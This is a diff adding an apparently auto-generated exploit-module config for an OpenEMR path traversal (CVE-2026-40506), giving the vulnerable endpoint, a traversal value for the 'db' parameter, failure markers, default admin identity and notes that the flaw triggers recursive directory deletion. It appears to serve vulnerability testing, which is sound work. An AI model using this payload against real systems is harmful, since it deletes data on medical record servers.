@@ -1,0 +1,54 @@
+{
+  "cve": "CVE-2026-40506",
+  "module_type": "auxiliary",
+  "name": "OpenEMR < 8.2.0 Path Traversal (CVE-2026-40506)",
+  "description": "OpenEMR before 8.2.0 contains a path traversal vulnerability in the standard_tables_manage.php interface where the db GET parameter is passed without validation to temp_dir_cleanup(), which joins the value to the PHP temporary directory path and recursively deletes the resulting directory. Attackers can supply a traversal sequence in the db parameter to resolve outside the intended temporary directory, and by chaining this with an open redirect in dicom_frame.php, an unauthenticated attacker can deliver a crafted URL that triggers arbitrary recursive directory deletion within an authenticated ",
+  "author": "AMENDER / Rezwanul Haque",
+  "disclosure_date": "17-08-26",
+  "poc_source": "synth-from-scratch",
+  "poc_url": "https://github.com/openemr/openemr/commit/2d8a69f0f343c8e8c6ee1b42d224c24a7a4ba415",
+  "references": [
+    [
+      "CVE",
+      "2026-40506"
+    ],
+    [
+      "CWE",
+      "22"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/security/advisories/GHSA-hj9x-33vw-5g3x"
+    ],
+    [
+      "URL",
+      "https://github.com/openemr/openemr/commit/2d8a69f0f343c8e8c6ee1b42d224c24a7a4ba415"
+    ]
+  ],
+  "vuln_class": "path_traversal",
+  "vuln_endpoint": "/interface/super/standard_tables_manage.php",
+  "vuln_method": "GET",
+  "vuln_params": {
+    "db": "../../../../tmp/amndr_probe"
+  },
+  "confirm_pattern": "",
+  "fail_markers": [
+    "Not authorized",
+    "Access denied",
+    "login_screen.php",
+    "unauthorized",
+    "You are not authorized"
+  ],
+  "identity": "admin",
+  "default_username": "admin",
+  "default_site": "default",
+  "default_filepath": "",
+  "synthesized": true,
+  "poc_path": "data/pocs/synth_cve_2026_40506.py",
+  "_affected": "< 8.2.0",
+  "_low_confidence_fields": [
+    "confirm",
+    "identity"
+  ],
+  "_notes": "AUTO-BUILT config (Wave-2 prep, not yet run). Path traversal in standard_tables_manage.php db param -> temp_dir_cleanup() recursive delete. DESTRUCTIVE (recursive rmdir); confirm only against a seeded throwaway dir. Advisory says unauth via dicom_frame.php open-redirect chain; direct call needs admin. | poc=synth-from-scratch | LOW-CONFIDENCE: confirm, identity"
+}
